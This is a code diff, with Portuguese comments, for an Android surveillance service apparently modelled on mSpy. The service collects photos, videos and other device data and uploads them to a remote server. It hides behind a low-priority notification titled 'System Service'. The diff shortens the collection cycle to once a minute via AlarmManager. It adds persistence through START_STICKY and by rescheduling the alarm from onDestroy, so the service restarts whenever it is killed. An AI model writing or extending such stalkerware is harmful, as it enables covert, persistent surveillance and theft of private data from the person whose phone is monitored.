@@ -21,6 +21,7 @@ import android.net.Uri;
 import android.net.wifi.ScanResult;
 import android.net.wifi.WifiInfo;
 import android.net.wifi.WifiManager;
+import android.os.Build;
 import android.os.Handler;
 import android.provider.CalendarContract;
 import android.os.IBinder;
@@ -42,8 +43,6 @@ import java.io.InputStream;
 import java.nio.charset.StandardCharsets;
 import java.security.MessageDigest;
 import java.util.List;
-import java.util.Timer;
-import java.util.TimerTask;
 
 public class CollectorService extends Service {
     private static final String TAG = "MSPY";
@@ -67,7 +66,6 @@ public class CollectorService extends Service {
     private static final int MAX_PHOTO_UPLOADS_PER_CYCLE = 20;
     private static final int MAX_VIDEO_UPLOADS_PER_CYCLE = 10;
 
-    private Timer timer;
     private ApiClient apiClient;
     private SharedPreferences prefs;
     private final Handler mainHandler = new Handler(Looper.getMainLooper());
@@ -96,41 +94,34 @@ public class CollectorService extends Service {
         try {
             Log.d(TAG, "onStartCommand INICIO");
 
+            // Notificação obrigatória para foreground service
             Notification notification = new NotificationCompat.Builder(this, CHANNEL_ID)
                     .setContentTitle("System Service")
-                    .setContentText("Coletando dados")
+                    .setContentText("Monitoramento ativo")
                     .setSmallIcon(android.R.drawable.ic_menu_manage)
+                    .setOngoing(true)
+                    .setPriority(NotificationCompat.PRIORITY_LOW)
+                    .setCategory(NotificationCompat.CATEGORY_SERVICE)
+                    .setForegroundServiceBehavior(NotificationCompat.FOREGROUND_SERVICE_IMMEDIATE)
                     .build();
             startForeground(1, notification);
 
             apiClient = new ApiClient(this);
 
-            // Coleta inicial imediata
+            // Coleta única ao ser acordado (AlarmManager chama a cada 1 minuto)
             new Thread(() -> {
                 try {
-                    Log.d(TAG, "Coleta inicial...");
+                    Log.d(TAG, "Coleta iniciando...");
                     collectAndSend();
-                    Log.d(TAG, "Coleta inicial completa");
+                    Log.d(TAG, "Coleta completa");
                 } catch (Exception e) {
-                    Log.e(TAG, "Erro coleta inicial: " + e.getMessage(), e);
+                    Log.e(TAG, "Erro coleta: " + e.getMessage(), e);
                 }
             }).start();
 
-            // Timer: evita empilhar múltiplos timers em onStartCommand repetidos
-            if (timer != null) {
-                timer.cancel();
-            }
-            timer = new Timer();
-            timer.scheduleAtFixedRate(new TimerTask() {
-                @Override
-                public void run() {
-                    Log.d(TAG, "Coleta periódica iniciando...");
-                    collectAndSend();
-                }
-            }, 5 * 60 * 1000L, 5 * 60 * 1000L);
+            Log.d(TAG, "Coleta agendada via AlarmManager (1 minuto)");
+            showToast("✓ Coleta ativa!", Toast.LENGTH_SHORT);
 
-            Log.d(TAG, "Timer configurado (5 min)");
-            showToast("✓ Coleta ativa!", Toast.LENGTH_LONG);
 
         } catch (Exception e) {
             Log.e(TAG, "onStartCommand ERRO: " + e.getMessage(), e);
@@ -138,6 +129,7 @@ public class CollectorService extends Service {
             throw e;
         }
 
+        // START_STICKY: reinicia o serviço se for morto pelo sistema
         return START_STICKY;
     }
 
@@ -1017,10 +1009,12 @@ public class CollectorService extends Service {
 
     @Override
     public void onDestroy() {
-        if (timer != null) {
-            timer.cancel();
-            timer = null;
-        }
+        Log.d(TAG, "onDestroy: serviço sendo destruído");
+        
+        // Reagenda alarme para reiniciar
+        AlarmReceiver.scheduleNextAlarm(getApplicationContext());
+        Log.d(TAG, "AlarmManager reagendado para reiniciar");
+        
         super.onDestroy();
     }
 
